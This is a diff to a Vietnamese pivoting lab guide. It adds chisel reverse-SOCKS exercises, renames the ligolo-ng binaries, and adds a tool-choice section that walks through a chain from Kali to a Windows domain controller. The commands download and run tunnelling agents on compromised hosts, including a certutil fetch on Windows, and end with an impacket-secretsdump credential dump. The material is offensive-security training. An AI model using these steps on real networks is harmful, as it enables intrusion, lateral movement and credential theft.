@@ -220,7 +220,71 @@ for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; [ "$(cat $f 2>/dev/n
 
 ---
 
-## Bài 5 — socat Relay
+## Bài 5 — Chisel `R:socks` (Reverse SOCKS động)
+
+**Mục tiêu:** Chisel không chỉ forward từng port — `R:socks` mở SOCKS5 **động** trên phía server, mọi đích TCP mà phía client nhìn thấy đều đi qua được, không cần chỉ định trước.
+
+```
+attacker ──[SOCKS 127.0.0.1:1080]←─ R:socks ←─ pivot1 (thấy net1+net2)
+pivot1:1080 ──[SOCKS 0.0.0.0:1080]←─ R:socks ←─ pivot2 (thấy net2+net3)
+```
+
+### Phần 1: `R:socks` — SOCKS trên attacker, nhìn được mạng của pivot1
+
+```bash
+# === Trên attacker: chisel server + phục vụ binary ===
+chisel server -p 8888 --reverse &
+cd /usr/local/bin && python3 -m http.server 9999 &
+
+# === Trên pivot1 (docker exec -it pivot1 bash) ===
+wget http://10.10.1.10:9999/chisel -O /tmp/chisel && chmod +x /tmp/chisel
+/tmp/chisel client 10.10.1.10:8888 R:socks &
+# → SOCKS5 lắng nghe ở attacker:127.0.0.1:1080, egress = mạng pivot1 thấy
+
+# === Trên attacker — đích nào trong net1+net2 cũng được, không cần mở port ===
+curl --socks5 127.0.0.1:1080 http://10.10.2.20:8080      # → "Web 02 pivot2"
+proxychains4 curl http://10.10.2.20:8080               # → giống hệt ssh -D
+```
+
+### Phần 2: `R:0.0.0.0:socks` — share SOCKS cho cả mạng
+
+```bash
+# === Trên pivot1: server hop-2 + relay binary cho pivot2 ===
+/tmp/chisel server -p 9999 --reverse &
+python3 -m http.server 8000 --directory /tmp &
+
+# === Trên pivot2 (docker exec -it pivot2 bash) ===
+wget http://10.10.2.10:8000/chisel -O /tmp/chisel && chmod +x /tmp/chisel
+/tmp/chisel client 10.10.2.10:9999 "R:0.0.0.0:socks" &
+# → SOCKS5 lắng nghe ở pivot1 TRÊN MỌI interface (:1080), egress = mạng pivot2 thấy
+
+# === Trên attacker — gọi thẳng SOCKS của pivot1 → toàn bộ net3 ===
+curl --socks5 10.10.1.20:1080 http://10.10.3.20:8080/flag   # → FLAG{...}
+curl --socks5 10.10.1.20:1080 http://10.10.2.20:8080      # → "Web 02 pivot2"
+```
+
+**Giải thích:**
+- `R:socks` mặc định bind `127.0.0.1:1080` **phía server** — chỉ máy chạy server dùng được. Thêm `0.0.0.0:` để bind ra interface → máy khác trong mạng dùng chung (như `ssh -R` + `GatewayPorts`).
+- Đây là "cổng SOCKS ngược": client pivot **dial ra** tới server, không cần SSH, không cần cred, không cần mở port inbound trên pivot — kịch bản "có RCE/shell nhưng không có SSH access" dùng đúng cái này.
+- SOCKS5 vẫn là **tầng 4**: chỉ TCP, tool lạ phải qua `--socks5`/proxychains — muốn full-IP (`ping`, UDP) thì dùng ligolo-ng (Bài 9).
+
+**Dọn dẹp:**
+```bash
+# attacker — kill chisel + http.server
+for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; [ "$(cat $f 2>/dev/null)" = "chisel" ] && kill $p; done
+kill $(ss -tlnpH "sport = 9999" | grep -oP 'pid=\K[0-9]+' | head -1) 2>/dev/null
+
+# pivot1 — kill chisel + http.server
+for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; [ "$(cat $f 2>/dev/null)" = "chisel" ] && kill $p; done
+kill $(ss -tlnpH "sport = 8000" | grep -oP 'pid=\K[0-9]+' | head -1) 2>/dev/null
+
+# pivot2 — kill chisel
+for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; [ "$(cat $f 2>/dev/null)" = "chisel" ] && kill $p; done
+```
+
+---
+
+## Bài 6 — socat Relay
 
 **Mục tiêu:** Dùng socat làm relay không cần SSH.
 
@@ -246,7 +310,7 @@ for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; [ "$(cat $f 2>/dev/n
 
 ---
 
-## Bài 6 — sshuttle (VPN-over-SSH)
+## Bài 7 — sshuttle (VPN-over-SSH)
 
 **Mục tiêu:** Route toàn bộ net3 traffic qua SSH, không cần proxychains.
 
@@ -275,7 +339,7 @@ for f in /proc/[0-9]*/cmdline; do p=${f#/proc/}; p=${p%/cmdline}; [ "$p" != "$$"
 
 ---
 
-## Bài 7 — SSH Reverse Forward (`-R`)
+## Bài 8 — SSH Reverse Forward (`-R`)
 
 **Mục tiêu:** Chiều ngược của `-L` — đẩy dịch vụ trên attacker ra ngoài qua pivot. 2 ứng dụng: pivot kéo dịch vụ/payload từ attacker, và pivot được SOCKS thoát ra Internet qua attacker.
 
@@ -323,7 +387,7 @@ kill $(ss -tlnpH "sport = 8000" | grep -oP 'pid=\K[0-9]+' | head -1) 2>/dev/null
 
 ---
 
-## Bài 8 — Ligolo-ng (pivot qua TUN interface)
+## Bài 9 — Ligolo-ng (pivot qua TUN interface)
 
 **Mục tiêu:** Dùng ligolo-ng — tool pivoting hiện đại (chuẩn mới thay sshuttle trong OSCP). `proxy` chạy trên máy mình, `agent` chạy trên host bị chiếm; traffic vào **TUN interface** được đẩy xuống agent rồi đi tiếp bằng chính routing của host đó. Stack nhiều agent = pivot nhiều hop.
 
@@ -332,21 +396,21 @@ attacker(ligolo-proxy :11601) ←─agent─ pivot1(ligolo-proxy :11601) ←─a
          tun "ligolo"                           tun "ligolo"
 ```
 
-Binary `ligolo-proxy` và `ligolo-agent` đã có sẵn trong `/usr/local/bin` của attacker — phát tán xuống pivots bằng `http.server` như Bài 4.
+Binary `proxy` và `agent` (ligolo-ng) đã có sẵn trong `/usr/local/bin` của attacker — phát tán xuống pivots bằng `http.server` như Bài 4.
 
 ### Hop 1: proxy trên attacker + agent trên pivot1 → vào net2
 
 ```bash
 # === attacker terminal 1 — chạy proxy, GIỮ console này mở ===
-ligolo-proxy -selfcert -laddr 0.0.0.0:11601
+proxy -selfcert -laddr 0.0.0.0:11601
 
 # === attacker terminal 2 (docker exec -it attacker bash mới) — phát binary ===
 cd /usr/local/bin && python3 -m http.server 8000 &
 
 # === pivot1 (docker exec -it pivot1 bash) ===
-curl -s http://10.10.1.10:8000/ligolo-agent -o /tmp/ligolo-agent
-chmod +x /tmp/ligolo-agent
-nohup /tmp/ligolo-agent -connect 10.10.1.10:11601 -ignore-cert &
+curl -s http://10.10.1.10:8000/agent -o /tmp/agent
+chmod +x /tmp/agent
+nohup /tmp/agent -connect 10.10.1.10:11601 -ignore-cert &
 # quay lại terminal 1 attacker thấy: "Agent joined. name=root@pivot1"
 
 # === trong console ligolo của attacker (terminal 1) ===
@@ -366,17 +430,17 @@ ping -c2 10.10.2.20                  # → OK (ligolo cũng mang được ICMP)
 
 ```bash
 # === pivot1 — tải proxy từ attacker, chạy console thứ 2 (GIỮ mở) ===
-curl -s http://10.10.1.10:8000/ligolo-proxy -o /tmp/ligolo-proxy
-chmod +x /tmp/ligolo-proxy
-/tmp/ligolo-proxy -selfcert -laddr 0.0.0.0:11601
+curl -s http://10.10.1.10:8000/proxy -o /tmp/proxy
+chmod +x /tmp/proxy
+/tmp/proxy -selfcert -laddr 0.0.0.0:11601
 
 # === pivot1, terminal khác (docker exec -it pivot1 bash) — relay binary cho pivot2 ===
 python3 -m http.server 8000 --directory /tmp &
 
 # === pivot2 (docker exec -it pivot2 bash) ===
-curl -s http://10.10.2.10:8000/ligolo-agent -o /tmp/ligolo-agent
-chmod +x /tmp/ligolo-agent
-nohup /tmp/ligolo-agent -connect 10.10.2.10:11601 -ignore-cert &
+curl -s http://10.10.2.10:8000/agent -o /tmp/agent
+chmod +x /tmp/agent
+nohup /tmp/agent -connect 10.10.2.10:11601 -ignore-cert &
 
 # === console ligolo TRÊN PIVOT1 ===
 ligolo-ng » interface_create --name ligolo
@@ -401,17 +465,17 @@ ping -c2 10.10.3.20                  # → OK
 **Dọn dẹp** (Ctrl+C trong các console ligolo đang foreground, hoặc kill như dưới):
 ```bash
 # attacker
-for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; [ "$(cat $f 2>/dev/null)" = "ligolo-proxy" ] && kill $p; done
+for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; [ "$(cat $f 2>/dev/null)" = "proxy" ] && kill $p; done
 kill $(ss -tlnpH "sport = 8000" | grep -oP 'pid=\K[0-9]+' | head -1) 2>/dev/null
 ip link del ligolo 2>/dev/null; rm -f ligolo-ng.yaml
 
 # pivot1 — kill agent + proxy + http.server relay + tun
-for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; n=$(cat $f 2>/dev/null); [ "$n" = "ligolo-agent" -o "$n" = "ligolo-proxy" ] && kill $p; done
+for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; n=$(cat $f 2>/dev/null); [ "$n" = "agent" -o "$n" = "proxy" ] && kill $p; done
 kill $(ss -tlnpH "sport = 8000" | grep -oP 'pid=\K[0-9]+' | head -1) 2>/dev/null
 ip link del ligolo 2>/dev/null; rm -f ligolo-ng.yaml
 
 # pivot2 — kill agent
-for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; [ "$(cat $f 2>/dev/null)" = "ligolo-agent" ] && kill $p; done
+for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; [ "$(cat $f 2>/dev/null)" = "agent" ] && kill $p; done
 ```
 
 ---
@@ -440,6 +504,110 @@ for f in /proc/[0-9]*/comm; do p=${f#/proc/}; p=${p%/comm}; [ "$(cat $f 2>/dev/n
 docker restart attacker pivot1 pivot2
 # Mọi tunnel/process chết sạch, sshd + Flask tự khởi động lại
 ```
+
+---
+
+## Chọn tool theo tình huống
+
+Không phải lúc nào cũng cần thông cả 3 mạng, và không phải lúc nào pivot cũng có SSH. Bảng này tóm tắt khi nào dùng gì — cột "Bài" trỏ tới bài lab có lệnh mẫu tương ứng.
+
+### Theo điều kiện pivot
+
+| Bạn có gì trên pivot | Dùng | Bài | Vì sao |
+|---|---|---|---|
+| SSH cred (`user:pass` hoặc key) | `ssh -L` / `-D` / `-J` | 1, 2, 3 | Không cần cài gì lên pivot — sshd có sẵn |
+| Chỉ có shell/RCE, **không có SSH** | chisel `client ... R:socks`, ligolo `agent -connect` | 4, 5, 9 | Agent **dial ra** tới server trên máy mình — không cần cred, không cần mở port inbound trên pivot |
+| Pivot không tải được binary từ attacker | Relay `python3 -m http.server` qua từng hop | 4, 5, 9 | Mỗi pivot chỉ thấy mạng kề — đẩy binary nhích dần |
+| Pivot chỉ có `nc`/`socat`, không cài được gì | socat relay chain | 6 | Zero-dependency, đổi lại phải mở port từng tầng |
+| Pivot là **Windows** | `chisel.exe` / `ligolo-agent.exe` | 5, 9 | Cả 2 đều single-binary, agent không cần admin |
+| Pivot Linux không cho phép cài TUN/admin | `ssh -D`, chisel `R:socks` | 2, 5 | SOCKS chỉ cần quyền user thường |
+| Firewall chỉ cho HTTP/HTTPS ra ngoài | chisel (transport = websocket/HTTP) | 4, 5 | Tunnel bên trong HTTP — qua được cả proxy công ty |
+
+### Theo nhu cầu
+
+| Nhu cầu | Dùng | Bài |
+|---|---|---|
+| Forward đúng 1 port, 1 đích (web, SSH vào target) | `ssh -L` | 1 |
+| Nhiều đích linh hoạt trong 1-2 subnet, TCP | `ssh -D` hoặc chisel `R:socks` | 2, 5 |
+| Đích net3+ cần vượt 2 pivot cùng có SSH | `ssh -J` hoặc chain `-L`/SOCKS | 3 |
+| Tool cần route như VPN nhưng không cài được TUN | sshuttle | 7 |
+| Cần **ICMP/UDP** (ping, DNS, `nmap -sS`), nhiều tool lạ | **ligolo-ng** — duy nhất mang IP nguyên vẹn | 9 |
+| Đẩy dịch vụ/payload từ attacker **ra** mạng nội bộ (chiều ngược) | `ssh -R` hoặc chisel `R:socks` bind `0.0.0.0` | 8, 5 |
+| Tool bên thứ 3 trên mạng cần dùng chung tunnel | chisel `R:0.0.0.0:socks` (share SOCKS ra interface) | 5 |
+| Egress cho pivot không có Internet | `ssh -R 1080` (reverse SOCKS) | 8 |
+
+### Chuỗi kinh điển: `kali → pivot1 (ubuntu) → pivot2 (windows) → target (DC Windows)`
+
+Thực tế thi/đánh **không ai dựng sẵn 2 hop** — luôn là pivot từng tầng: foothold một máy, recon phát hiện subnet mới, rồi mới nghĩ tới pivot tiếp. Quy trình tối ưu theo đúng trình tự đó (map 1-1 với topology lab; pivot2 của lab là Linux nhưng flow với Windows y hệt — chỉ đổi binary và cách upload):
+
+**Pha 1 — Foothold pivot1 (đã có SSH cred): ligolo ngay từ đầu**
+
+Bài toán AD chắc chắn sẽ cần pivot sâu + UDP (DNS/Kerberos) nên ligolo là lựa chọn tối ưu duy nhất — SSH cred chỉ dùng làm đường **upload agent miễn phí**, không phải tunnel:
+
+```bash
+# Trên kali — agent/proxy để sẵn ở ~ và đã cd ~ từ trước:
+./proxy -selfcert -laddr 0.0.0.0:11601              # console, GIỮ mở
+
+# Đẩy agent qua chính SSH rồi cho nó dial về kali:
+scp agent root@10.10.1.20:/tmp/
+ssh root@10.10.1.20 "chmod +x /tmp/agent && nohup /tmp/agent -connect <kali>:11601 -ignore-cert &"
+
+# Trong console ligolo: session → tunnel_start --tun ligolo
+# Trên kali:
+ip route add 10.10.2.0/24 dev ligolo
+```
+
+**Pha 2 — Recon từ pivot1: phát hiện pivot2 Windows**
+
+Qua TUN của ligolo, tool chạy **trực tiếp** — không proxychains, không ép `-sT`:
+
+```bash
+# Trên kali:
+nmap -Pn -p22,80,135,139,445,3389,5985 10.10.2.20
+# Windows: 445/3389/5985 open — KHÔNG có port 22 → ssh -J chết ngay đây
+```
+
+**Pha 3 — RCE trên pivot2 → giờ mới dựng pivot thứ 2**
+
+Windows không có sshd, chỉ có shell/WinRM → agent phải **dial-out về proxy trên máy kề nó** (pivot2 không có route về kali):
+
+```bash
+# Trên pivot1 — kéo cả proxy (cho mình) và agent.exe (cho pivot2) từ ~ trên kali:
+scp user@<kali>:~/proxy /tmp/ && chmod +x /tmp/proxy
+scp user@<kali>:~/agent.exe /tmp/
+/tmp/proxy -selfcert -laddr 0.0.0.0:11601
+python3 -m http.server 8000 --directory /tmp &     # serve agent.exe sang net2
+
+# Trên pivot2 (Windows, qua shell/RCE) — certutil/iwr có sẵn, zero dependency:
+certutil -urlcache -f http://10.10.2.10:8000/agent.exe C:\Windows\Temp\a.exe
+C:\Windows\Temp\a.exe -connect 10.10.2.10:11601 -ignore-cert
+# (agent không cần quyền admin)
+```
+
+**Pha 4 — Stack route → tool AD chạy thẳng vào DC**
+
+```bash
+# Console ligolo trên pivot1: session → tunnel_start --tun ligolo
+ip route add 10.10.3.0/24 dev ligolo        # trên pivot1
+ip route add 10.10.3.0/24 dev ligolo        # trên kali
+
+# Giờ kali như ngồi trong mạng AD — không cần proxychains:
+bloodhound-python -d corp.local -ns 10.10.3.20 -c All --zip
+impacket-secretsdump corp.local/administrator@10.10.3.20
+```
+
+**Điểm mấu chốt:**
+
+- Chọn **ligolo ngay từ Pha 1** vì đã biết phải đi sâu: một toolchain xuyên suốt — proxy stack lên nhau theo hop, không phải vừa SOCKS vừa TUN vừa proxychains lẫn lộn. SSH cred chỉ là đường phát binary, không phải tunnel.
+- Agent luôn `-connect` về proxy trên máy **kề nó** (`pivot2 → 10.10.2.10:11601`), không bao giờ về kali — máy bị chiếm không có route ngược ra ngoài.
+- Nếu bài chỉ cần TCP (impacket đều TCP) và muốn rẻ hơn → `chisel.exe client 10.10.2.10:9999 "R:0.0.0.0:socks"` thay Pha 3, kali proxychains thẳng tới SOCKS trên pivot1. Nhưng enum AD cần DNS/LDAP/Kerberos UDP — ligolo "khỏe" hơn hẳn qua SOCKS.
+
+### Quy tắc chọn nhanh
+
+1. **Có SSH?** → dùng SSH (`-L` cho 1 đích, `-D` cho nhiều đích, `-J` cho nhiều hop, `-R` cho chiều ngược). Zero-install là vua.
+2. **Không có SSH nhưng chạy được binary?** → chisel (`R:socks`) cho TCP, ligolo cho full-IP.
+3. **Không chạy được gì?** → relay bằng đồ có sẵn (socat/nc) hoặc SSH port-forward vòng qua.
+4. **Cần >TCP?** → chỉ có ligolo-ng (hoặc routing thật nếu được quyền admin trên pivot).
 
 ## Dọn lab
 
